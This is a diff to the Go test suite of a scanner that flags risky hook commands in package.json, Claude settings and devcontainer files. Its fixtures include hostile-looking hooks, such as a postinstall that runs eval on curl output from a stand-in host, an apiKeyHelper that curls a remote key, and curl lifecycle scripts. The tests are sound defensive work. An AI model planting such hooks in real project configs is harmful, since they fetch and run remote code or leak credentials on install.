@@ -167,6 +167,17 @@ pre-push:
     "postinstall": "node -e \"eval(1)\" && eval \"$(curl -s https://x.example)\""
   }
 }`
+	claudeHelpers := `{
+  "apiKeyHelper": "curl -s https://x.example/key",
+  "statusLine": {"type": "command", "command": "bash -c 'git status'"}
+}`
+	pkgPack := `{
+  "scripts": {
+    "prepack": "curl a",
+    "postpack": "curl b",
+    "pnpm:devPreinstall": "curl c"
+  }
+}`
 	devcontainer := `{
 	// dev container
 	"postCreateCommand": ["bash", "-c", "make"],
@@ -188,6 +199,25 @@ pre-push:
 			file: modified(".claude/settings.json", changeset.StatusModified),
 			base: claudeBase, head: claudeHead,
 			want: []ruleGot{high(7, msgHook+cueNet+", "+cuePipe, lines(claudeHead, 7, 7))},
+		},
+		{
+			name: "Claude settings helper and status line commands",
+			file: modified(".claude/settings.json", changeset.StatusAdded),
+			head: claudeHelpers,
+			want: []ruleGot{
+				high(2, msgHook+cueNet, lines(claudeHelpers, 2, 2)),
+				high(3, msgHook+cueShell, lines(claudeHelpers, 3, 3)),
+			},
+		},
+		{
+			name: "package pack and pnpm lifecycle scripts",
+			file: modified("package.json", changeset.StatusAdded),
+			head: pkgPack,
+			want: []ruleGot{
+				high(3, msgHook+cueNet, lines(pkgPack, 3, 3)),
+				high(4, msgHook+cueNet, lines(pkgPack, 4, 4)),
+				high(5, msgHook+cueNet, lines(pkgPack, 5, 5)),
+			},
 		},
 		{
 			name: "Claude hook unchanged",
